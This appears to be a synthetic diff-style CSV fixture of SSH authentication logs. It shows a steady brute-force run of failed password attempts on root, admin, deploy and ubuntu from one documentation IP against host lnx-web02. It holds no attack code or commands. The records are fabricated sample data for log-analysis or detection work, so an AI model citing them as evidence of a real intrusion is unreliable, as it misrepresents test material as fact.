+d06c7f21-382e-4de3-bc83-d38eb3dfdadb,2026-03-02T08:44:38.000Z,lnx-web02,sshd,20139,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 42119 ssh2
+b8eaba00-7123-46ec-af86-60f5c406b909,2026-03-02T08:44:40.000Z,lnx-web02,sshd,20140,admin,192.0.2.50,fallo,Failed password for admin from 192.0.2.50 port 35250 ssh2
+2de293a4-4f14-4866-a3a5-5661d15ca022,2026-03-02T08:44:42.000Z,lnx-web02,sshd,20141,admin,192.0.2.50,fallo,Failed password for admin from 192.0.2.50 port 30521 ssh2
+f7720b4b-e0ad-4bf7-9a00-d58f7b4dc325,2026-03-02T08:44:44.000Z,lnx-web02,sshd,20142,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 37162 ssh2
+241766c1-1d6a-4d4a-9a9c-309682ca77f9,2026-03-02T08:44:46.000Z,lnx-web02,sshd,20143,admin,192.0.2.50,fallo,Failed password for admin from 192.0.2.50 port 31898 ssh2
+457ea01e-0da3-4f52-bbb1-4190e1a29c20,2026-03-02T08:44:48.000Z,lnx-web02,sshd,20144,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 31626 ssh2
+1b814db6-1683-47f0-934f-a068b9162246,2026-03-02T08:44:50.000Z,lnx-web02,sshd,20145,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 31715 ssh2
+49eae6fe-423a-43e2-8569-2cd2eca08659,2026-03-02T08:44:52.000Z,lnx-web02,sshd,20146,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 40018 ssh2
+0bc6fc9b-2c88-4768-b59f-27a4b0bdf8be,2026-03-02T08:44:54.000Z,lnx-web02,sshd,20147,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 35585 ssh2
+88f0b778-2e83-4d14-a29a-544e4a58c6a7,2026-03-02T08:44:56.000Z,lnx-web02,sshd,20148,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 54313 ssh2
+a002e76b-3edf-44e6-8559-692ef646070e,2026-03-02T08:44:58.000Z,lnx-web02,sshd,20149,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 36251 ssh2
+327f8c45-2a97-4d92-a2fc-a6fcd958cee8,2026-03-02T08:45:00.000Z,lnx-web02,sshd,20150,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 54623 ssh2
+fc31d6c4-ec9b-40a1-b321-5de1a7d074e5,2026-03-02T08:45:02.000Z,lnx-web02,sshd,20151,admin,192.0.2.50,fallo,Failed password for admin from 192.0.2.50 port 30180 ssh2
+b67b0090-ce7e-4f35-b250-c07196e373f0,2026-03-02T08:45:04.000Z,lnx-web02,sshd,20152,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 41044 ssh2
+67afd26e-947e-4159-b883-53e8f86a90ab,2026-03-02T08:45:06.000Z,lnx-web02,sshd,20153,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 36866 ssh2
+bbfb3320-5795-4358-812c-d2b971a3abb2,2026-03-02T08:45:08.000Z,lnx-web02,sshd,20154,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 50952 ssh2
+cf2f9284-1a0f-4f9c-920c-484826b15f43,2026-03-02T08:45:10.000Z,lnx-web02,sshd,20155,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 56355 ssh2
+8e67243b-b1d1-47a4-8062-bd78c4faf22c,2026-03-02T08:45:12.000Z,lnx-web02,sshd,20156,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 33032 ssh2
+7786fbff-fa79-4db2-a44e-874c75b5a1e2,2026-03-02T08:45:14.000Z,lnx-web02,sshd,20157,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 38547 ssh2
+1b3d8215-467e-4698-a40f-364a0c8590a3,2026-03-02T08:45:16.000Z,lnx-web02,sshd,20158,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 58074 ssh2
+2e4b67db-30c6-4ff6-8f0a-43ce4284fb99,2026-03-02T08:45:18.000Z,lnx-web02,sshd,20159,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 56549 ssh2
+7e026d51-f013-4e5a-8c8c-14d0803cb695,2026-03-02T08:45:20.000Z,lnx-web02,sshd,20160,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 33328 ssh2
+c1ed47be-a390-43a2-a835-6a298d2f5f94,2026-03-02T08:45:22.000Z,lnx-web02,sshd,20161,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 36108 ssh2
+e2adfe19-dae9-43fd-91df-1c65f8379a3f,2026-03-02T08:45:24.000Z,lnx-web02,sshd,20162,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 41513 ssh2
+b3590972-0e7c-4b1e-85c9-c2ab17c2167f,2026-03-02T08:45:26.000Z,lnx-web02,sshd,20163,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 36136 ssh2
+8eb657de-1405-42b8-a3c3-1529f1a3dbd6,2026-03-02T08:45:28.000Z,lnx-web02,sshd,20164,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 33332 ssh2
+24b56a4b-d3e3-4552-bb15-70295e7cd18b,2026-03-02T08:45:30.000Z,lnx-web02,sshd,20165,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 46979 ssh2
+e0e76dcc-3987-41a6-b204-4428aeb10951,2026-03-02T08:45:32.000Z,lnx-web02,sshd,20166,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 30161 ssh2
+0170529a-0592-4a3f-b170-e936b410a663,2026-03-02T08:45:34.000Z,lnx-web02,sshd,20167,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 53879 ssh2
+240bc2f0-369b-4ce3-8cf9-a30a84971847,2026-03-02T08:45:36.000Z,lnx-web02,sshd,20168,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 40412 ssh2
+0ac83c91-224a-4462-96c7-05ae833d5ca1,2026-03-02T08:45:38.000Z,lnx-web02,sshd,20169,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 38411 ssh2
+2dbb9501-af97-4340-a02f-95c47d04631c,2026-03-02T08:45:40.000Z,lnx-web02,sshd,20170,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 47527 ssh2
+d8ac3784-70c6-44f2-85f9-f1f9cf5b36b3,2026-03-02T08:45:42.000Z,lnx-web02,sshd,20171,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 57368 ssh2
+58f84064-8f55-45f8-a0fa-195fc282b879,2026-03-02T08:45:44.000Z,lnx-web02,sshd,20172,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 46923 ssh2
+92baaf2b-e4dc-4e48-9bfb-80fbd165821a,2026-03-02T08:45:46.000Z,lnx-web02,sshd,20173,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 39581 ssh2
+41978887-e3af-4fe0-b09e-6a1903b8ee56,2026-03-02T08:45:48.000Z,lnx-web02,sshd,20174,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 39245 ssh2
+155397ff-8ca9-4aa6-93ed-790bb2970d93,2026-03-02T08:45:50.000Z,lnx-web02,sshd,20175,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 45150 ssh2
+05400ef3-b27d-486a-9b86-316dcaf0afb6,2026-03-02T08:45:52.000Z,lnx-web02,sshd,20176,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 36272 ssh2
+0880328e-8542-4abe-b045-6f6d5c63486c,2026-03-02T08:45:54.000Z,lnx-web02,sshd,20177,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 39166 ssh2
+4864aa5c-d2e3-4516-a47d-2ad4d9f235d0,2026-03-02T08:45:56.000Z,lnx-web02,sshd,20178,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 50783 ssh2
+54707731-e615-47b0-9252-4de33284743f,2026-03-02T08:45:58.000Z,lnx-web02,sshd,20179,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 50154 ssh2
+bf986b92-af60-4adf-9b8d-9330bb2256bd,2026-03-02T08:46:00.000Z,lnx-web02,sshd,20180,admin,192.0.2.50,fallo,Failed password for admin from 192.0.2.50 port 42543 ssh2
+4643f195-6f6b-4505-a82f-850e601997f7,2026-03-02T08:46:02.000Z,lnx-web02,sshd,20181,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 59770 ssh2
+5fd01b5c-6f15-4537-9b64-e170a1831590,2026-03-02T08:46:04.000Z,lnx-web02,sshd,20182,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 31966 ssh2
+290ce0f8-7ae0-425e-a7a0-0fd2aed24998,2026-03-02T08:46:06.000Z,lnx-web02,sshd,20183,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 51056 ssh2
+797e80b9-1f7c-4c62-a755-04f62d66b4a2,2026-03-02T08:46:08.000Z,lnx-web02,sshd,20184,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 32945 ssh2
+ee53c6b1-43c9-4f3b-9103-62fefc2333e9,2026-03-02T08:46:10.000Z,lnx-web02,sshd,20185,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 44724 ssh2
+8acae856-b670-489c-a3c2-0916128d215f,2026-03-02T08:46:12.000Z,lnx-web02,sshd,20186,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 37039 ssh2
+3e2ddac8-96f0-46b3-bedd-00ccbb5b9c0b,2026-03-02T08:46:14.000Z,lnx-web02,sshd,20187,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 57551 ssh2
+57c413a9-1b15-4294-ab5f-eaf4baf7006a,2026-03-02T08:46:16.000Z,lnx-web02,sshd,20188,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 43477 ssh2
+1b2b1af1-ffbe-4aef-93ab-ad7e2468f3ca,2026-03-02T08:46:18.000Z,lnx-web02,sshd,20189,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 31090 ssh2
+b796fc91-73dc-4fde-8c30-77d7dba26115,2026-03-02T08:46:20.000Z,lnx-web02,sshd,20190,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 36200 ssh2
+10e0d4a9-8178-4655-93f1-cc8b1325eda5,2026-03-02T08:46:22.000Z,lnx-web02,sshd,20191,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 59407 ssh2
+730a3d68-ec2e-47d3-8675-9106312540a5,2026-03-02T08:46:24.000Z,lnx-web02,sshd,20192,admin,192.0.2.50,fallo,Failed password for admin from 192.0.2.50 port 58437 ssh2
+7bfa81ee-fe7c-41b4-88c1-17706ed38f6e,2026-03-02T08:46:26.000Z,lnx-web02,sshd,20193,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 55262 ssh2
+af5e2fdb-5f18-4393-ab12-604cdef6ca81,2026-03-02T08:46:28.000Z,lnx-web02,sshd,20194,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 31228 ssh2
+df7a8f3c-51f7-4c08-8d89-11d10f7e2802,2026-03-02T08:46:30.000Z,lnx-web02,sshd,20195,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 48390 ssh2
+b789da36-1060-4330-8a94-f81017ad990d,2026-03-02T08:46:32.000Z,lnx-web02,sshd,20196,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 31868 ssh2
+85db3d93-ce22-47e2-b77a-2ae1840bba46,2026-03-02T08:46:34.000Z,lnx-web02,sshd,20197,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 35447 ssh2
+35a7b2a0-2d1e-4455-b1ba-24227104f03b,2026-03-02T08:46:36.000Z,lnx-web02,sshd,20198,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 40650 ssh2
+54f8f56b-ef2b-4bbd-91ff-b947f1ac6a51,2026-03-02T08:46:38.000Z,lnx-web02,sshd,20199,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 42537 ssh2
+84686065-7f82-45c1-a4e3-e5c20a915e15,2026-03-02T08:46:40.000Z,lnx-web02,sshd,20200,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 47779 ssh2
+ebb96a40-7824-40e4-836a-dd64cf1c97b8,2026-03-02T08:46:42.000Z,lnx-web02,sshd,20201,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 33800 ssh2
+84a57e94-1137-4936-b333-444c4ec49bbe,2026-03-02T08:46:44.000Z,lnx-web02,sshd,20202,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 54902 ssh2
+75525de7-7114-411b-87c4-5feeb15749c4,2026-03-02T08:46:46.000Z,lnx-web02,sshd,20203,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 34048 ssh2
+af3eee32-b1c0-4f12-b09c-3dfdf0d7f3bc,2026-03-02T08:46:48.000Z,lnx-web02,sshd,20204,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 43927 ssh2
+0783d3ef-c336-476b-b0e4-cc132340627a,2026-03-02T08:46:50.000Z,lnx-web02,sshd,20205,admin,192.0.2.50,fallo,Failed password for admin from 192.0.2.50 port 44145 ssh2
+869e0174-f2d9-44ae-8dba-314722bbc7ff,2026-03-02T08:46:52.000Z,lnx-web02,sshd,20206,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 44436 ssh2
+c2a4fde9-dca9-450f-b81a-4930d1238506,2026-03-02T08:46:54.000Z,lnx-web02,sshd,20207,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 51290 ssh2
+5b309dc0-c8aa-4e17-b279-9f19958edd0e,2026-03-02T08:46:56.000Z,lnx-web02,sshd,20208,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 42174 ssh2
+b88d94c4-c129-4f82-8cd4-cc7c59e35fd9,2026-03-02T08:46:58.000Z,lnx-web02,sshd,20209,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 48150 ssh2
+4e178b53-7a1a-4b16-81d8-91506a5340a6,2026-03-02T08:47:00.000Z,lnx-web02,sshd,20210,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 40074 ssh2
+8a9ddc26-dc09-4ae2-bde4-487fcbef0a28,2026-03-02T08:47:02.000Z,lnx-web02,sshd,20211,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 35339 ssh2
+df8cc940-00aa-4827-90d6-3386839e21e8,2026-03-02T08:47:04.000Z,lnx-web02,sshd,20212,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 45016 ssh2
+8d8dc560-7ef3-47da-bc8e-2aac86e40a5d,2026-03-02T08:47:06.000Z,lnx-web02,sshd,20213,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 44075 ssh2
+e19f1347-dadb-4153-8210-bf84f55ae4c3,2026-03-02T08:47:08.000Z,lnx-web02,sshd,20214,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 40807 ssh2
+67aa9ddf-a18c-4a78-848f-c147c697d6a1,2026-03-02T08:47:10.000Z,lnx-web02,sshd,20215,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 33189 ssh2
+e0b50d1b-f479-4c7c-b2b2-2ce2dec4f166,2026-03-02T08:47:12.000Z,lnx-web02,sshd,20216,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 59169 ssh2
+b6fd0101-cd4e-4ec4-8588-453d7675f74c,2026-03-02T08:47:14.000Z,lnx-web02,sshd,20217,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 31017 ssh2
+fb35c9c1-72f8-4c57-ae45-0b245d5498c8,2026-03-02T08:47:16.000Z,lnx-web02,sshd,20218,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 32546 ssh2
+e861ac75-a737-4f86-a37d-342ebef19914,2026-03-02T08:47:18.000Z,lnx-web02,sshd,20219,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 52753 ssh2
+fb08163f-7889-4c51-98d0-17fde5bdbaf9,2026-03-02T08:47:20.000Z,lnx-web02,sshd,20220,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 39016 ssh2
+ed7f6796-40ee-4114-831c-1d6d84323c73,2026-03-02T08:47:22.000Z,lnx-web02,sshd,20221,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 54508 ssh2
+72faa68c-ee1c-4ed8-a34c-c9c18dc63401,2026-03-02T08:47:24.000Z,lnx-web02,sshd,20222,admin,192.0.2.50,fallo,Failed password for admin from 192.0.2.50 port 36733 ssh2
+12470314-ec38-4269-93bc-206ddbac9022,2026-03-02T08:47:26.000Z,lnx-web02,sshd,20223,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 50410 ssh2
+45350911-97f1-48d2-a2d9-99fcea02ee1b,2026-03-02T08:47:28.000Z,lnx-web02,sshd,20224,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 52451 ssh2
+1ec34772-6649-462c-876f-de136604bce0,2026-03-02T08:47:30.000Z,lnx-web02,sshd,20225,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 38318 ssh2
+a6af9bbc-fdf7-4fed-b6d6-8dfe613dc41b,2026-03-02T08:47:32.000Z,lnx-web02,sshd,20226,admin,192.0.2.50,fallo,Failed password for admin from 192.0.2.50 port 37635 ssh2
+4dab00ab-e462-479a-8dbc-3a3db6563be3,2026-03-02T08:47:34.000Z,lnx-web02,sshd,20227,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 52861 ssh2
+d0e9b3da-97a2-4e73-a74d-e4032ae6b28b,2026-03-02T08:47:36.000Z,lnx-web02,sshd,20228,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 42365 ssh2
+23a6435e-a64e-4bb0-8477-7a7191395e49,2026-03-02T08:47:38.000Z,lnx-web02,sshd,20229,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 51194 ssh2
+f9f3d90d-9e24-4681-ad89-d9a9527a9440,2026-03-02T08:47:40.000Z,lnx-web02,sshd,20230,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 41393 ssh2
+66028485-62d8-44db-8ae5-d9a4731eb437,2026-03-02T08:47:42.000Z,lnx-web02,sshd,20231,admin,192.0.2.50,fallo,Failed password for admin from 192.0.2.50 port 44628 ssh2
+de8dc4bc-9dde-4d8c-8a6e-664001a74ffd,2026-03-02T08:47:44.000Z,lnx-web02,sshd,20232,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 35592 ssh2
+1c0821ab-c37f-4d3a-94d8-0f929252bfd8,2026-03-02T08:47:46.000Z,lnx-web02,sshd,20233,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 43473 ssh2
+ace53d54-c595-4fa5-9dab-a3241d382a8c,2026-03-02T08:47:48.000Z,lnx-web02,sshd,20234,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 56409 ssh2
+fa5d92a0-d1fe-4b9e-835b-f9f96d82a08a,2026-03-02T08:47:50.000Z,lnx-web02,sshd,20235,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 34763 ssh2
+82f2fec5-4bc8-4850-b87d-fa7b6508ac61,2026-03-02T08:47:52.000Z,lnx-web02,sshd,20236,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 44850 ssh2
+ced9d3dd-0195-46ba-95e4-fb4892ba4c78,2026-03-02T08:47:54.000Z,lnx-web02,sshd,20237,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 40111 ssh2
+3967fe35-d573-45f2-a181-b3fe096bf897,2026-03-02T08:47:56.000Z,lnx-web02,sshd,20238,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 38174 ssh2
+1c7afa6b-f904-4971-b700-db2f90a9bc72,2026-03-02T08:47:58.000Z,lnx-web02,sshd,20239,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 57072 ssh2
+fab20c73-f84d-4321-acfc-6f3cb69a902f,2026-03-02T08:48:00.000Z,lnx-web02,sshd,20240,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 37293 ssh2
+fcf34450-ad75-4bbb-b178-fd11f82b122d,2026-03-02T08:48:02.000Z,lnx-web02,sshd,20241,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 38798 ssh2
+4a76d6cf-6680-432f-b2b8-6451a2c6caea,2026-03-02T08:48:04.000Z,lnx-web02,sshd,20242,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 31951 ssh2
+39a478e3-4f04-453e-b496-0bc9b6c605a8,2026-03-02T08:48:06.000Z,lnx-web02,sshd,20243,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 30342 ssh2
+9dde75ad-4ef0-4079-8c4c-39b80aecd8f7,2026-03-02T08:48:08.000Z,lnx-web02,sshd,20244,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 44601 ssh2
+d4a34959-0b8d-4c27-be1b-8cd63e00a2db,2026-03-02T08:48:10.000Z,lnx-web02,sshd,20245,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 57041 ssh2
+f5b803f5-e6f8-49bd-a3a3-da58360d3904,2026-03-02T08:48:12.000Z,lnx-web02,sshd,20246,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 56876 ssh2
+d4622568-8783-4d7a-a4ac-e3e2ec33937f,2026-03-02T08:48:14.000Z,lnx-web02,sshd,20247,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 43150 ssh2
+7f99e362-a4af-4f15-bf21-38fb222f20b4,2026-03-02T08:48:16.000Z,lnx-web02,sshd,20248,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 54201 ssh2
+ffaa4f66-1bd0-4987-b404-1526fc7fee1a,2026-03-02T08:48:18.000Z,lnx-web02,sshd,20249,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 55598 ssh2
+97155df3-15e8-44fd-8f6c-d83b626b35f8,2026-03-02T08:48:20.000Z,lnx-web02,sshd,20250,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 47277 ssh2
+346f74c9-434b-4592-983d-4b4599768edb,2026-03-02T08:48:22.000Z,lnx-web02,sshd,20251,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 43539 ssh2
+2e7e7c17-f30f-485d-b113-7f9196a24add,2026-03-02T08:48:24.000Z,lnx-web02,sshd,20252,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 44000 ssh2
+d9f8dde6-de7b-4c00-93ea-be739e1b8353,2026-03-02T08:48:26.000Z,lnx-web02,sshd,20253,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 36580 ssh2
+20904f13-7bcb-4582-b153-629ae4d37815,2026-03-02T08:48:28.000Z,lnx-web02,sshd,20254,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 55694 ssh2
+d928093b-8801-464c-9689-302fc072f3f9,2026-03-02T08:48:30.000Z,lnx-web02,sshd,20255,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 56512 ssh2
+ac6177c8-9cfe-43ce-8c59-a5cbe14c2020,2026-03-02T08:48:32.000Z,lnx-web02,sshd,20256,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 55959 ssh2
+e1e77507-7c14-4b08-8150-8b7e39ed9385,2026-03-02T08:48:34.000Z,lnx-web02,sshd,20257,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 40915 ssh2
+ddaff547-3d2c-4ca7-a537-a10686caeead,2026-03-02T08:48:36.000Z,lnx-web02,sshd,20258,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 48438 ssh2
+a54743d5-4773-4a01-874b-134fb1e0bcd5,2026-03-02T08:48:38.000Z,lnx-web02,sshd,20259,admin,192.0.2.50,fallo,Failed password for admin from 192.0.2.50 port 39839 ssh2
+48cfab80-04cb-4286-9913-e04a10b5181e,2026-03-02T08:48:40.000Z,lnx-web02,sshd,20260,admin,192.0.2.50,fallo,Failed password for admin from 192.0.2.50 port 32289 ssh2
+67745264-6f30-45ce-8c4c-71a9ab189728,2026-03-02T08:48:42.000Z,lnx-web02,sshd,20261,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 30961 ssh2
+c395d15c-e7be-415a-867f-2df5b0393d63,2026-03-02T08:48:44.000Z,lnx-web02,sshd,20262,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 31336 ssh2
+bcec27a1-47b4-4e95-98c6-e4426855f50e,2026-03-02T08:48:46.000Z,lnx-web02,sshd,20263,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 44627 ssh2
+e1eaf1cb-bee5-4f4b-9043-504f5ae927cc,2026-03-02T08:48:48.000Z,lnx-web02,sshd,20264,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 39473 ssh2
+3b3a2eb5-353b-49fa-b7df-a4cc3c7cd26d,2026-03-02T08:48:50.000Z,lnx-web02,sshd,20265,admin,192.0.2.50,fallo,Failed password for admin from 192.0.2.50 port 40207 ssh2
+eca05278-8c22-421e-aefc-acfd935676b4,2026-03-02T08:48:52.000Z,lnx-web02,sshd,20266,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 44060 ssh2
+19d0ef7f-b19a-40c2-810b-bd785d076426,2026-03-02T08:48:54.000Z,lnx-web02,sshd,20267,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 31565 ssh2
+bf418697-47e6-4e27-8b53-80718afdd169,2026-03-02T08:48:56.000Z,lnx-web02,sshd,20268,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 39252 ssh2
+2e2564fe-44dc-4a8e-a40d-0c20ea2469c7,2026-03-02T08:48:58.000Z,lnx-web02,sshd,20269,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 45063 ssh2
+7a553f6b-4c57-44ef-ba9f-33753c748e8d,2026-03-02T08:49:00.000Z,lnx-web02,sshd,20270,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 57308 ssh2
+a0560c80-ef93-4c94-b07e-e4ffa6be5bdf,2026-03-02T08:49:02.000Z,lnx-web02,sshd,20271,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 44222 ssh2
+cbbd6119-6600-43bc-a599-a448484d6d5d,2026-03-02T08:49:04.000Z,lnx-web02,sshd,20272,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 41354 ssh2
+0a2ba877-07b0-4ed5-970c-c261921a65f6,2026-03-02T08:49:06.000Z,lnx-web02,sshd,20273,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 36233 ssh2
+285402f4-b32f-4415-921a-5ab29dbd993d,2026-03-02T08:49:08.000Z,lnx-web02,sshd,20274,admin,192.0.2.50,fallo,Failed password for admin from 192.0.2.50 port 41607 ssh2
+54dd4d3d-f778-47c0-a740-86f3282b963a,2026-03-02T08:49:10.000Z,lnx-web02,sshd,20275,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 44981 ssh2
+2ecdbe05-ec0d-453b-ab6d-d90b772acdee,2026-03-02T08:49:12.000Z,lnx-web02,sshd,20276,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 52713 ssh2
+cb722465-0bad-4618-b2f4-9bba9b48d0e3,2026-03-02T08:49:14.000Z,lnx-web02,sshd,20277,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 55699 ssh2
+7013cf9c-a69e-414b-9bdd-c28addba8abf,2026-03-02T08:49:16.000Z,lnx-web02,sshd,20278,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 44966 ssh2
+1223329e-8c90-48cd-95fb-30980a1f5d46,2026-03-02T08:49:18.000Z,lnx-web02,sshd,20279,admin,192.0.2.50,fallo,Failed password for admin from 192.0.2.50 port 52442 ssh2
+4b680866-a166-453f-a9c8-c441f3859050,2026-03-02T08:49:20.000Z,lnx-web02,sshd,20280,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 55763 ssh2
+18995a95-a254-4b83-aca9-5ccb36f6987e,2026-03-02T08:49:22.000Z,lnx-web02,sshd,20281,root,192.0.2.50,fallo,Failed password for root from 192.0.2.50 port 56343 ssh2
+13d8a6e9-a974-4250-9807-7f2bee739714,2026-03-02T08:49:24.000Z,lnx-web02,sshd,20282,ubuntu,192.0.2.50,fallo,Failed password for ubuntu from 192.0.2.50 port 38054 ssh2
+fd8b2f8b-6d9f-4b2e-b482-20deaa415e88,2026-03-02T08:49:26.000Z,lnx-web02,sshd,20283,deploy,192.0.2.50,fallo,Failed password for deploy from 192.0.2.50 port 48229 ssh2
